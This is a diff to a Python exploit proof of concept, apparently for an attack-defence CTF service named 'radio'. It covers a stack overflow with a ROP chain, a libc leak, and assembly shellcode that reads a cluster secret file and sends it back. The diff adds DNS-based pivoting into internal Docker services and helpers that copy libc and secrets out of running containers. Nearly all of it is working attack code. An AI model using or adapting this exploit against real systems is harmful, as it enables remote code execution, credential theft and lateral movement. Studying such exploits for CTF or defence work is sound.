@@ -17,9 +17,19 @@ OFFSET = 232
 POP_RDI_RBP = 0x40F155; POP_RSI = 0x485e66; POP_RDX = 0x48c4d4; POP_RCX = 0x44894b
 PAGE = 0x88d000
 LIBDIR = os.environ.get("RADIO_TARGETS", "/tmp/radio_targets")
-LIBC = os.environ.get("FRONT_LIBC", LIBDIR + "/libc_v1.so.6")
+LIBC = os.environ.get("FRONT_LIBC")
 
-_l = ELF(LIBC, checksec=False)
+_l = None
+
+
+def _libc():
+    """libc of the shipped v1 image, loaded on demand. If there is no local
+    copy, it is copied out of the running front container, so the PoC needs no
+    pre-populated /tmp/radio_targets."""
+    global _l
+    if _l is None:
+        _l = ELF(LIBC or ensure_libc(1), checksec=False)
+    return _l
 _plt = {"send": 0x40A350, "recv": 0x40A1F0, "fcntl": 0x40A3E0, "pause": 0x40A030, "write": 0x40A230, "read": 0x40AAF0, "poll": 0x40AB80, "signal": 0x40A8D0}
 _got_write = 0x889140
 
@@ -78,25 +88,112 @@ outer:
     mov esi, 4                 /* F_SETFL */
     xor edx, edx               /* clear O_NONBLOCK */
     syscall
-    /* handshake: [u32 ip(net)] [u16 port(net)] */
-    xor eax, eax               /* read */
+    /* handshake: [u8 name_len][name][u16 port(net)] -- resolve the Docker
+       service name over the embedded DNS (127.0.0.11) from inside front, so
+       the attacker never needs the victim's internal IPs or docker access. */
+    xor eax, eax               /* read name_len */
     mov edi, r15d
-    lea rsi, [rsp-0x300]
-    mov edx, 6
+    lea rsi, [rsp-0x600]
+    mov edx, 1
     syscall
-    cmp rax, 6
+    cmp rax, 1
     jne exit
-    mov eax, 41                /* socket */
+    movzx ecx, byte ptr [rsp-0x600]
+    test ecx, ecx
+    jz exit
+    cmp ecx, 16
+    ja exit
+    xor eax, eax               /* read the name */
+    mov edi, r15d
+    lea rsi, [rsp-0x5f0]
+    mov edx, ecx
+    syscall
+    movzx ecx, byte ptr [rsp-0x600]
+    cmp rax, rcx
+    jne exit
+    xor eax, eax               /* read the port (network order) */
+    mov edi, r15d
+    lea rsi, [rsp-0x640]
+    mov edx, 2
+    syscall
+    cmp rax, 2
+    jne exit
+
+    /* ---- build a DNS A query for the name ----------------------------- */
+    lea rdi, [rsp-0x700]
+    xor eax, eax
+    mov ecx, 8
+    cld
+    rep stosq
+    lea rdi, [rsp-0x700]
+    mov dword ptr [rdi], 0x00010000
+    mov dword ptr [rdi+4], 0x00000100
+    mov dword ptr [rdi+8], 0
+    movzx ecx, byte ptr [rsp-0x600]
+    mov byte ptr [rdi+12], cl
+    mov r8, rdi
+    lea r9, [rdi+13]
+    lea rsi, [rsp-0x5f0]
+    mov rdi, r9
+    rep movsb
+    mov byte ptr [rdi], 0
+    mov dword ptr [rdi+1], 0x01000100
+    lea r14, [rdi+5]
+    sub r14, r8                /* r14 = query length */
+
+    mov word ptr [rsp-0x680], 2
+    mov word ptr [rsp-0x67e], 0x3500       /* 127.0.0.11:53 */
+    mov dword ptr [rsp-0x67c], 0x0b00007f
+    mov qword ptr [rsp-0x678], 0
+
+    mov eax, 41                /* socket(AF_INET, SOCK_DGRAM) */
+    mov edi, 2
+    mov esi, 2
+    xor edx, edx
+    syscall
+    mov r12, rax
+    mov eax, 44                /* sendto */
+    mov edi, r12d
+    lea rsi, [rsp-0x700]
+    mov edx, r14d
+    xor r10d, r10d
+    lea r8, [rsp-0x680]
+    mov r9d, 16
+    syscall
+    mov eax, 45                /* recvfrom */
+    mov edi, r12d
+    lea rsi, [rsp-0x900]
+    mov edx, 512
+    xor r10d, r10d
+    xor r8d, r8d
+    xor r9d, r9d
+    syscall
+    mov r14, rax
+    mov eax, 3                 /* close(dns) */
+    mov edi, r12d
+    syscall
+    test r14, r14
+    jle dns_fail
+    movzx ecx, byte ptr [rsp-0x600]
+    lea rdx, [rcx+rcx+30]      /* docker echoes the name uncompressed */
+    mov rax, r14
+    sub rax, rdx
+    cmp rax, 4
+    jb dns_fail
+    lea rsi, [rsp-0x900]
+    add rsi, rdx
+    mov eax, dword ptr [rsi]   /* resolved IPv4 */
+    mov dword ptr [rsp-0x31c], eax
+
+    mov eax, 41                /* socket(AF_INET, SOCK_STREAM) */
     mov edi, 2
     mov esi, 1
     xor edx, edx
     syscall
     mov r13, rax
     mov word ptr [rsp-0x320], 2
-    mov ax, word ptr [rsp-0x2fc]
+    mov ax, word ptr [rsp-0x640]
     mov word ptr [rsp-0x31e], ax
-    mov eax, dword ptr [rsp-0x300]
-    mov dword ptr [rsp-0x31c], eax
     mov qword ptr [rsp-0x318], 0
     mov eax, 42                /* connect */
     mov edi, r13d
@@ -105,9 +202,12 @@ outer:
     syscall
     mov byte ptr [rsp-0x2e0], 0
     test rax, rax
-    jns conn_ok
+    jns send_status
     mov byte ptr [rsp-0x2e0], 0xff
-conn_ok:
+    jmp send_status
+dns_fail:
+    mov byte ptr [rsp-0x2e0], 0xff
+send_status:
     mov eax, 1                 /* write status byte */
     mov edi, r15d
     lea rsi, [rsp-0x2e0]
@@ -171,7 +271,7 @@ exit:
     xor edi, edi
     syscall
 secret_path:
-    .asciz "/run/secrets/cluster_secret"
+    .asciz "/run/radio-secrets/cluster_secret"
 exfil_buf:
     .space 64
 """
@@ -216,6 +316,15 @@ def _recvn(s, n, timeout=6):
     return b
 
 
+def name_handshake(name, port):
+    """Tunnel handshake: [u8 len][name][u16 port(net)]. The shellcode resolves
+    the name via the container's embedded DNS; no internal IP is needed."""
+    nb = name.encode() if isinstance(name, str) else name
+    if not 1 <= len(nb) <= 16:
+        raise ValueError("bad service name %r" % (name,))
+    return bytes([len(nb)]) + nb + struct.pack("!H", port)
+
+
 class Tunnel:
     """One in-process RCE; can open sequential target connections."""
 
@@ -225,8 +334,8 @@ class Tunnel:
         self.sA.close()
         if len(leak) != 8:
             raise RuntimeError("libc leak failed")
-        self.base = struct.unpack("<Q", leak)[0] - _l.symbols["write"]
-        self.mprotect = self.base + _l.symbols["mprotect"]
+        self.base = struct.unpack("<Q", leak)[0] - _libc().symbols["write"]
+        self.mprotect = self.base + _libc().symbols["mprotect"]
         self.sB = _send_overflow(payload_stage(self.mprotect), host, port)
         time.sleep(0.4)
         self.sB.sendall(SC)
@@ -234,13 +343,14 @@ class Tunnel:
         self.secret = _recvn(self.sB, 64).strip()
         self.cur = None
 
-    def connect(self, ip, port):
+    def connect(self, name, port):
+        """Connect (from inside front) to internal service <name>:<port>."""
         self.sB.settimeout(6)
-        self.sB.sendall(socket.inet_aton(ip) + struct.pack("!H", port))
+        self.sB.sendall(name_handshake(name, port))
         st = _recvn(self.sB, 1, 6)
         if st != b"\x00":
-            raise RuntimeError("connect to %s:%d failed (%r)" % (ip, port, st))
-        self.cur = (ip, port)
+            raise RuntimeError("connect to %s:%d failed (%r)" % (name, port, st))
+        self.cur = (name, port)
         return self
 
     def close_target(self):
@@ -276,24 +386,63 @@ def do_rpc(tun, secret, sid, opcode, payload=b"", rid=1):
 ROOT = os.path.dirname(os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
 
 
-def find_secret(version):
-    for pat in ("deploy/v%d/secrets/cluster_secret" % version,
-                "dist/v%d/secrets/cluster_secret" % version):
-        p = os.path.join(ROOT, pat)
-        if os.path.exists(p):
-            return open(p).read().strip().encode()
-    raise FileNotFoundError("cluster_secret for v%d not found under %s" % (version, ROOT))
+def _docker_ps():
+    """[(container_name, image_tag)] for running containers."""
+    import subprocess
+    out = subprocess.check_output(
+        ["docker", "ps", "--format", "{{.Names}}\t{{.Image}}"]).decode()
+    rows = []
+    for line in out.splitlines():
+        if "\t" in line:
+            name, image = line.split("\t", 1)
+            rows.append((name, image))
+    return rows
+
+
+def find_container(version, svc):
+    """Locate a running service container by its image tag ``radio/<svc>:vN``.
+
+    Independent of the Compose project name, so it works both for the local
+    ``radio-dist-vN`` test project and for the deployed ``radio-service``
+    project (where the container name carries no version at all).
+    """
+    v = int(version)
+    img = "radio/%s:v%d" % (svc, v)
+    rows = _docker_ps()
+    for name, image in rows:
+        if image == img:
+            return name
+    # tolerate a registry/repository prefix, e.g. docker.io/radio/social:v3
+    for name, image in rows:
+        if image.rsplit("/", 1)[-1] == "%s:v%d" % (svc, v):
+            return name
+    raise RuntimeError("no running v%d %s container (image %s)" % (v, svc, img))
+
+
+def ensure_libc(version, path=None):
+    """Return a local path to the image's libc for offset math, extracting it
+    from the running front container if it is not already on disk."""
+    import subprocess
+    v = int(version)
+    path = path or os.environ.get("RADIO_TARGETS_LIBC_V%d" % v) \
+        or os.path.join(LIBDIR, "libc_v%d.so.6" % v)
+    if os.path.exists(path) and os.path.getsize(path) > 0:
+        return path
+    here = os.path.dirname(os.path.abspath(__file__))
+    for cand in ("libc.so.6", "libc_v%d.so.6" % v):
+        bundled = os.path.join(here, cand)
+        if os.path.exists(bundled) and os.path.getsize(bundled) > 0:
+            return bundled
+    os.makedirs(os.path.dirname(path) or ".", exist_ok=True)
+    name = find_container(v, "front")
+    subprocess.check_call(
+        ["docker", "cp", "%s:/lib/x86_64-linux-gnu/libc.so.6" % name, path],
+        stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    return path
 
 
 def find_auth(version):
-    import subprocess
-    names = subprocess.check_output(["docker", "ps", "--format", "{{.Names}}"]).decode().split()
-    cands = [n for n in names if n.endswith("-v%d-auth-1" % version)]
-    if not cands:
-        cands = [n for n in names if ("v%d-" % version) in n and n.endswith("-auth-1")]
-    if not cands:
-        raise RuntimeError("no running v%d auth container" % version)
-    return cands[0]
+    return find_container(version, "auth")
 
 
 def auth_ip(name):
@@ -308,6 +457,33 @@ def auth_ip(name):
         if v.get("IPAddress"):
             return v["IPAddress"]
     raise RuntimeError("no IPv4 for %s" % name)
+
+
+def service_ip(version, svc):
+    """IPv4 of <svc> on the internal network shared with front."""
+    return auth_ip(find_container(version, svc))
+
+
+def find_secret(version):
+    """Organizer-side shortcut only (the exploits themselves steal the secret
+    via the front RCE). Prefer a local secrets file, else copy it out of the
+    running container's per-VM secret volume."""
+    for pat in ("deploy/v%d/secrets/cluster_secret" % version,
+                "dist/v%d/secrets/cluster_secret" % version):
+        p = os.path.join(ROOT, pat)
+        if os.path.exists(p):
+            return open(p).read().strip().encode()
+    import subprocess, tempfile
+    name = find_container(version, "auth")
+    fd, tmp = tempfile.mkstemp()
+    os.close(fd)
+    try:
+        subprocess.check_call(
+            ["docker", "cp", "%s:/run/radio-secrets/cluster_secret" % name, tmp],
+            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        return open(tmp, "rb").read().strip()
+    finally:
+        os.unlink(tmp)
 
 
 if __name__ == "__main__":
